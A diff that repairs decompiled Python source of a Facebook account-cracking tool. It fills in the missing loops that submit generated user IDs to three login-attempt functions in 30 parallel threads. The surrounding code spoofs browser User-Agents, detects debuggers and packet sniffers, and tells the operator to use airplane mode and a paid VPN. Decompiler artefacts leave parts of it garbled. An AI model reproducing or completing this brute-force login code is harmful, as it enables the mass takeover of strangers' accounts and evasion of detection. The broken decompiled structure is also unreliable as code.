@@ -88,6 +88,9 @@ def approval():
 
 
 
+    except Exception:
+        pass
+
 try:
     r = requests.get('https://www.google.com', timeout = 10)
     
@@ -140,7 +143,6 @@ try:
                 def sec():
                     '''sec'''
                     __firstlineno__ = 141
-                    __classdict__ = <NODE:36>
                     __doc__ = '\nA security class to detect debugging and packet sniffing tools.\n'
                     
                     def __init__(self):
@@ -165,8 +167,8 @@ try:
                     
                     def fuck(self):
                         '''
-Terminates the script if tampering is detected.
-'''
+                        Terminates the script if tampering is detected.
+                        '''
                         print(' \x1b[1;32m Congratulations ! ')
                         self.linex()
                         exit()
@@ -179,7 +181,6 @@ Terminates the script if tampering is detected.
                     __static_attributes__ = ('__module__', '__qualname__')
                     __classdictcell__ = __classdict__
 
-                sec = <NODE:27>(sec, 'sec')
                 method = []
                 oks = []
                 cps = []
@@ -237,8 +238,8 @@ Terminates the script if tampering is detected.
                 
                 def window11():
                     '''
-Generates another variant of a random Windows User-Agent string.
-'''
+                    Generates another variant of a random Windows User-Agent string.
+                    '''
                     chrome_major = random.randint(140, 154)
                     A = f'''Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{chrome_major}.0.0.0 Safari/537.36'''
                     B = f'''Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/{chrome_major}.0.0.0 Safari/537.36'''
@@ -263,8 +264,8 @@ Generates another variant of a random Windows User-Agent string.
                 
                 def windows():
                     '''
-Generates a random Windows User-Agent string.
-'''
+                    Generates a random Windows User-Agent string.
+                    '''
                     aV = str(random.choice(range(10, 20)))
                     A = f'''Mozilla/5.0 (Windows; U; Windows NT {str(random.choice(range(5, 7)))}.1; en-US) AppleWebKit/534.{aV} (KHTML, like Gecko) Chrome/{str(random.choice(range(8, 12)))}.0.{str(random.choice(range(552, 661)))}.0 Safari/537.36{aV}'''
                     bV = str(random.choice(range(1, 36)))
@@ -305,8 +306,8 @@ Generates a random Windows User-Agent string.
                 
                 def window1():
                     '''
-Generates another variant of a random Windows User-Agent string.
-'''
+                    Generates another variant of a random Windows User-Agent string.
+                    '''
                     aV = str(random.choice(range(10, 20)))
                     A = f'''Mozilla/5.0 (Windows; U; Windows NT {random.choice(range(6, 11))}.0; en-US) AppleWebKit/534.{aV} (KHTML, like Gecko) Chrome/{random.choice(range(80, 122))}.0.{random.choice(range(4000, 7000))}.0 Safari/534.{aV}'''
                     bV = str(random.choice(range(1, 36)))
@@ -337,9 +338,9 @@ Generates another variant of a random Windows User-Agent string.
                 
                 def w761():
                     '''
-Generates a randomly selected Windows Chrome
-or Facebook Web-style User-Agent string.
-'''
+                    Generates a randomly selected Windows Chrome
+                    or Facebook Web-style User-Agent string.
+                    '''
                     chrome_versions = [
                         '154.0.8037.92',
                         '154.0.8037.100',
@@ -373,8 +374,8 @@ or Facebook Web-style User-Agent string.
                 
                 def window761():
                     '''
-Generates a Windows Chrome User-Agent string.
-'''
+                    Generates a Windows Chrome User-Agent string.
+                    '''
                     chrome_versions = [
                         '40.0.2214.89',
                         '41.0.2272.118',
@@ -433,10 +434,10 @@ Generates a Windows Chrome User-Agent string.
                 
                 def generate_user_agent11():
                     '''
-Selects a mobile Chrome User-Agent template.
-Device and browser versions are examples, not
-verified current releases.
-'''
+                    Selects a mobile Chrome User-Agent template.
+                    Device and browser versions are examples, not
+                    verified current releases.
+                    '''
                     user22_agents = [
                         'Mozilla/5.0 (Linux; Android 14; TECNO CL6) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Mobile Safari/537.36',
                         'Mozilla/5.0 (Linux; Android 15; SM-S921B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/139.0.0.0 Mobile Safari/537.36',
@@ -575,8 +576,8 @@ verified current releases.
                 
                 def creationyear(uid):
                     '''
-Estimates the Facebook account creation year based on the UID.
-'''
+                    Estimates the Facebook account creation year based on the UID.
+                    '''
                     if len(uid) == 15:
                         if uid.startswith('1000000000'):
                             pass
@@ -663,8 +664,8 @@ Estimates the Facebook account creation year based on the UID.
                 
                 def BNG_71_():
                     '''
-Main menu function.
-'''
+                    Main menu function.
+                    '''
                     ____banner____()
                     print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mOLD CLONE')
                     linex()
@@ -679,8 +680,8 @@ Main menu function.
                 
                 def old_clone():
                     '''
-Menu for selecting old account cloning type.
-'''
+                    Menu for selecting old account cloning type.
+                    '''
                     ____banner____()
                     print('       \x1b[38;5;196m(\x1b[1;37mA\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;49m 2010-2014')
                     linex()
@@ -709,8 +710,8 @@ Menu for selecting old account cloning type.
                 
                 def old_One():
                     '''
-Cloning method for accounts from 2010-2014.
-'''
+                    Cloning method for accounts from 2010-2014.
+                    '''
                     user = []
                     ____banner____()
                     print(f'''       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;49mOld Code {Y}:{G} 2010-2014''')
@@ -729,13 +730,28 @@ Cloning method for accounts from 2010-2014.
                     print('       \x1b[38;5;196m(\x1b[1;37mC\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46m METHOD✅ C')
                     linex()
                     meth = input(f'''       \x1b[38;5;196m(\x1b[1;37m✘\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mCHOICE {W}(A/B/C): {Y}''').strip().upper()
-                # WARNING: Decompyle incomplete
+                    with tred(max_workers=30) as pool:
+                        ____banner____()
+                        print(f"       TOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
+                        print(f"       USE AIRPLANE & PAID VPN{G}")
+                        linex()
+                        for mal in user:
+                            uid = star + mal
+                            if meth == "A":
+                                pool.submit(login_1, uid)
+                                continue
+                            if meth == "B":
+                                pool.submit(login_2, uid)
+                                continue
+                            if meth == "C":
+                                pool.submit(login_3, uid)
+                            print(f"    {rad}[!] INVALID METHOD SELECTED")
 
                 
                 def old_Tow():
                     '''
-Cloning method for accounts with specific prefixes.
-'''
+                    Cloning method for accounts with specific prefixes.
+                    '''
                     user = []
                     ____banner____()
                     print(f'''       \x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mOLD CODE {Y}:{G} 2012-2013''')
@@ -758,13 +774,27 @@ Cloning method for accounts with specific prefixes.
                     print('       \x1b[38;5;196m(\x1b[1;37mC\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mMETHOD✅ C')
                     linex()
                     meth = input(f'''       \x1b[38;5;196m(\x1b[1;37m✘\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mCHOICE {W}(A/B/C): {Y}''').strip().upper()
-                # WARNING: Decompyle incomplete
+                    with tred(max_workers=30) as pool:
+                        ____banner____()
+                        print(f"       TOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
+                        print(f"       USE AIRPLANE & PAID VPN{G}")
+                        linex()
+                        for uid in user:
+                            if meth == "A":
+                                pool.submit(login_1, uid)
+                                continue
+                            if meth == "B":
+                                pool.submit(login_2, uid)
+                                continue
+                            if meth == "C":
+                                pool.submit(login_3, uid)
+                            print(f"    {rad}[!] INVALID METHOD SELECTED")
 
                 
                 def old_Tree():
                     '''
-Cloning method for accounts from 2004-2005.
-'''
+                    Cloning method for accounts from 2004-2005.
+                    '''
                     user = []
                     ____banner____()
                     print(f'''       \x1b[38;5;196m(\x1b[1;37m✘\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;38mOLD CODE {Y}:{G} 2009-2010 ''')
@@ -784,13 +814,27 @@ Cloning method for accounts from 2004-2005.
                     print('       \x1b[38;5;196m(\x1b[1;37mC\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mMETHOD✅ C')
                     linex()
                     meth = input(f'''       \x1b[38;5;196m(\x1b[1;37m✘\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mCHOICE {W}(A/B/C): {Y}''').strip().upper()
-                # WARNING: Decompyle incomplete
+                    with tred(max_workers=30) as pool:
+                        ____banner____()
+                        print(f"       TOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
+                        print(f"       USE AIRPLANE & PAID VPN{G}")
+                        linex()
+                        for uid in user:
+                            if meth == "A":
+                                pool.submit(login_1, uid)
+                                continue
+                            if meth == "B":
+                                pool.submit(login_2, uid)
+                                continue
+                            if meth == "C":
+                                pool.submit(login_3, uid)
+                            print(f"    {rad}[!] INVALID METHOD SELECTED")
 
                 
                 def old_Four():
                     '''
-Cloning method for accounts from 2004-2010.
-'''
+                    Cloning method for accounts from 2004-2010.
+                    '''
                     user = []
                     ____banner____()
                     print(f'''       \x1b[38;5;196m(\x1b[1;37m✘\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;38mOLD CODE {Y}:{G} 2004-2007 ''')
@@ -810,13 +854,27 @@ Cloning method for accounts from 2004-2010.
                     print('       \x1b[38;5;196m(\x1b[1;37mC\x1b[38;5;196m)\x1b[1;37m>\x1b[38;5;196m×\x1b[1;37m<\x1b[38;5;46mMETHOD✅ C')
                     linex()
                     meth = input(f'''       \x1b[38;5;196m(\x1b[1;37m✘\x1b[38;5;196m)\x1b[1;37m\x1b[38;5;196m\x1b[1;37m\x1b[38;5;46mCHOICE {W}(A/B/C): {Y}''').strip().upper()
-                # WARNING: Decompyle incomplete
+                    with tred(max_workers=30) as pool:
+                        ____banner____()
+                        print(f"       TOTAL ID FROM CRACK {Y}: {G} {limit}{W}")
+                        print(f"       USE AIRPLANE & PAID VPN{G}")
+                        linex()
+                        for uid in user:
+                            if meth == "A":
+                                pool.submit(login_1, uid)
+                                continue
+                            if meth == "B":
+                                pool.submit(login_2, uid)
+                                continue
+                            if meth == "C":
+                                pool.submit(login_3, uid)
+                            print(f"    {rad}[!] INVALID METHOD SELECTED")
 
                 
                 def login_1(uid):
                     '''
-Login attempt method 1.
-'''
+                    Login attempt method 1.
+                    '''
                     global loop
                     session = requests.session()
                     
@@ -887,8 +945,8 @@ Login attempt method 1.
                 
                 def login_2(uid):
                     '''
-Login attempt method 2.
-'''
+                    Login attempt method 2.
+                    '''
                     global loop
                     session = requests.session()
                     
@@ -959,8 +1017,8 @@ Login attempt method 2.
                 
                 def login_3(uid):
                     '''
-Login attempt method 3.
-'''
+                    Login attempt method 3.
+                    '''
                     global loop
                     session = requests.session()
                     
@@ -1028,18 +1086,13 @@ Login attempt method 3.
                             return None
 
 
-                if __name__ == '__main__':
-                    approval()
-                    BNG_71_()
-                return None
-                return None
-                except requests.exceptions.Timeout:
-                    print('Internet connection timed out. Please try again.')
-                    continue
-                    except ImportError:
-                        os.system(f'''pip install {module}''')
-                        continue
-                    continue
+    if __name__ == '__main__':
+        approval()
+        BNG_71_()
+except requests.exceptions.Timeout:
+    print('Internet connection timed out. Please try again.')
+except ImportError:
+    os.system(f'''pip install {module}''')
 
 
 
